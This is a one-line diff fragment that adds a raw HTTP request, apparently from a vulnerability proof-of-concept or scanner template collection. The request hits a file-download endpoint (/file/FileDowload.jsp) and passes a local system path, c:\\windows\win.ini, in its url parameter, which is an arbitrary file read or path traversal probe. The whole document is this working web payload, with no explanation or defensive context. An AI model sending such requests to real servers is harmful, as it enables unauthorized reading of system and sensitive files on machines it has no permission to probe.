@@ -1,0 +1,1 @@
+GET /file/FileDowload.jsp?url=c:\\windows\win.ini HTTP/1.1
